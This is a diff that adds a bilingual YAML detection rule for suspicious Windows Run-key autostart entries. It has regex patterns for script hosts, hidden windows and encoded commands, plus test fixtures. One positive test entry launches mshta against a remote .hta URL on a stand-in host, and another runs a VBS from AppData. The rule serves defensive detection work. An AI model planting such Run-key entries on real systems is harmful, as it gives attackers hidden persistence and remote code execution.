@@ -1,0 +1,31 @@
+id: MH-AUTO-001
+severity: high
+source: run_keys
+attack: [T1547.001, T1059]
+title:
+  ko: 스크립트를 숨겨 실행하는 시작 프로그램(Run 키)
+  en: Run key launches a script host suspiciously
+description:
+  ko: 로그인할 때 자동 실행되는 Run 키가 PowerShell·wscript·mshta 로 사용자 폴더의 파일이나 인터넷 주소를 실행합니다.
+  en: A Run key starts PowerShell, wscript or mshta against a user-writable file, a URL, or with a hidden window.
+recommendation:
+  ko: 값이 가리키는 스크립트 내용을 확인하고, 모르는 항목이면 Run 키 값과 스크립트 파일을 함께 제거하세요.
+  en: Read the script it points to; if unknown, remove both the Run value and the script.
+match:
+  all:
+    - field: value
+      regex: '\b(wscript|cscript|mshta|powershell|pwsh)(\.exe)?\b'
+    - any:
+        - field: value
+          regex: '\\(ProgramData|AppData|Temp|Users\\Public|Windows\\Temp)\\'
+        - field: value
+          regex: 'https?://'
+        - field: value
+          regex: '\s[-/]w(indowstyle)?\s+h(idden)?\b|FromBase64String|\s[-/]e(c|nc|ncodedcommand)?\s+[A-Za-z0-9+/=]{20,}'
+evidence: [key, name, value]
+tests:
+  positive:
+    - {key: 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run', name: upd, value: 'wscript.exe "C:\Users\a\AppData\Roaming\upd\run.vbs"'}
+    - {key: 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run', name: x, value: 'mshta.exe https://x.example/a.hta'}
+  negative:
+    - {key: 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run', name: OneDrive, value: '"C:\Users\a\AppData\Local\Microsoft\OneDrive\OneDrive.exe" /background'}
